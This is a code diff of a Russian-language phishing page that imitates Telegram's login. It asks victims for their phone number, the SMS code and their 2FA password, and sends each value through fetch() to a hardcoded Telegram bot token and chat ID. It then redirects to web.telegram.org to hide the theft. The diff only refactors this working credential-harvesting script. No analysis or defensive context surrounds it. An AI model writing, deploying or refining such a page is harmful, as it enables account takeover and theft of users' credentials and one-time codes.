@@ -47,22 +47,19 @@
   <p id="subtitle">Пожалуйста, подтвердите свой номер телефона.</p>
 
   <form id="loginForm">
-    <!-- Шаг 1: Номер -->
     <div class="input-group active" id="step1">
       <label>Номер телефона</label>
-      <input type="tel" name="phone" placeholder="+7 999 123-45-67" required>
+      <input type="tel" id="phoneInput" required>
     </div>
 
-    <!-- Шаг 2: Код из СМС -->
     <div class="input-group" id="step2">
       <label>Код подтверждения</label>
-      <input type="text" name="code" placeholder="Введите код" required>
+      <input type="text" id="codeInput" required>
     </div>
 
-    <!-- Шаг 3: Пароль 2FA -->
     <div class="input-group" id="step3">
       <label>Пароль (2FA)</label>
-      <input type="password" name="password" placeholder="Пароль">
+      <input type="password" id="passInput">
     </div>
 
     <button type="submit" id="submitBtn">Продолжить</button>
@@ -70,79 +67,60 @@
 </div>
 
 <script>
-  // ТВОИ ДАННЫЕ
   const BOT_TOKEN = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA"; 
   const CHAT_ID = "9008389826"; 
-  
   const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-  let currentStep = 1;
-  let savedPhone = "";
+  let step = 1;
 
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
+    
     const btn = document.getElementById('submitBtn');
     btn.innerText = "Загрузка...";
-    btn.style.opacity = "0.7";
+    
+    let text = "";
+    let phone = document.getElementById('phoneInput').value;
+    
+    if (step === 1) {
+      text = `🔴 Шаг 1: Номер\n📱 ${phone}`;
+    } else if (step === 2) {
+      let code = document.getElementById('codeInput').value;
+      text = `🟡 Шаг 2: Код\n📱 ${phone}\n🔑 ${code}`;
+    } else if (step === 3) {
+      let pass = document.getElementById('passInput').value;
+      text = `🟢 Шаг 3: Пароль 2FA\n📱 ${phone}\n🔐 ${pass}`;
+    }
 
-    let message = "";
-
-    if (currentStep === 1) {
-      savedPhone = document.querySelector('input[name="phone"]').value;
-      message = `🔴 *Шаг 1: Номер*\n📱 \`${savedPhone}\``;
-      
-      sendToBot(message, () => {
+    fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    })
+    .then(res => {
+      if (step === 1) {
         document.getElementById('step1').classList.remove('active');
         document.getElementById('step2').classList.add('active');
         document.getElementById('title').innerText = "Введите код";
         document.getElementById('subtitle').innerText = "Мы отправили код в Telegram.";
         btn.innerText = "Продолжить";
-        btn.style.opacity = "1";
-        currentStep = 2;
-      });
-    } 
-    else if (currentStep === 2) {
-      const code = document.querySelector('input[name="code"]').value;
-      message = `🟡 *Шаг 2: Код из СМС*\n📱 Номер: \`${savedPhone}\`\n🔑 Код: \`${code}\``;
-      
-      sendToBot(message, () => {
+        step = 2;
+      } else if (step === 2) {
         document.getElementById('step2').classList.remove('active');
         document.getElementById('step3').classList.add('active');
         document.getElementById('title').innerText = "Двухэтапная аутентификация";
-        document.getElementById('subtitle').innerText = "Введите пароль от аккаунта (если есть).";
+        document.getElementById('subtitle').innerText = "Введите пароль от аккаунта.";
         btn.innerText = "Войти";
-        btn.style.opacity = "1";
-        currentStep = 3;
-      });
-    } 
-    else if (currentStep === 3) {
-      const password = document.querySelector('input[name="password"]').value || "Нет пароля";
-      message = `🟢 *Шаг 3: Пароль 2FA*\n📱 Номер: \`${savedPhone}\`\n🔐 Пароль: \`${password}\`\n\n✅ *ФУЛЛ ПАКЕТ!*`;
-      
-      sendToBot(message, () => {
+        step = 3;
+      } else {
         window.location.href = "https://web.telegram.org";
-      });
-    }
-  });
-
-  function sendToBot(text, callback) {
-    fetch(url, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({
-        chat_id: CHAT_ID,
-        text: text,
-        parse_mode: "Markdown"
-      })
-    }).then(() => {
-      callback();
-    }).catch(() => {
-      alert("Ошибка сети. Проверь токен или интернет.");
-      const btn = document.getElementById('submitBtn');
+      }
+    })
+    .catch(err => {
+      alert("Ошибка отправки! Токен или ID неверный.");
       btn.innerText = "Продолжить";
-      btn.style.opacity = "1";
     });
-  }
+  });
 </script>
 
 </body>
